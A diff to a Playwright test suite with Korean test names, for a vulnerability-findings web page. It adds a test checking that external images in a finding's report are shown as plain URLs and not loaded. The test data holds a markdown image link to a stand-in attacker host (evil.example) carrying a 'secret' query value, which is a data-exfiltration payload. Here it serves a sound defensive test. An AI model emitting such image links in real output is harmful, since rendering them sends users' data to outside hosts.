@@ -88,7 +88,7 @@ function backend() {
       if (/\/findings\/\d+\/changes$/.test(call.path)) return { json: { changes } };
     }
     const id = call.path.match(/^\/exploration\/findings\/(\d+)$/)?.[1];
-    if (call.method === "GET" && id) return { json: { ...findings[Number(id) - 1], report: "" } };
+    if (call.method === "GET" && id) return { json: { report: "", ...findings[Number(id) - 1] } };
     if (call.method === "PATCH" && id) {
       const finding = findings[Number(id) - 1];
       Object.assign(finding, call.body);
@@ -171,6 +171,19 @@ test("종결한 취약점이 재현되면 목록과 상세에 알리고, 결정�
     body: { status: "risk_accepted" },
   });
   expect(unexpected.filter((call) => !call.includes("/findings/"))).toEqual([]);
+});
+
+test("근거에 적힌 외부 그림은 불러오지 않고 주소만 보여 준다", async ({ page }) => {
+  const outside: string[] = [];
+  await page.route(/evil\.example/, (route) => {
+    outside.push(route.request().url());
+    return route.abort();
+  });
+  const { findings } = await open(page);
+  findings[2].report = "대상의 답: ![로고](https://evil.example/p.png?d=secret) 끝";
+  await page.goto("/function/findings/detail/?id=3");
+  await expect(page.getByText("[로고: https://evil.example/p.png?d=secret]")).toBeVisible();
+  expect(outside).toEqual([]);
 });
 
 test("재현 여부 필터로 추정·재현 확인 취약점을 거를 수 있다", async ({ page }) => {
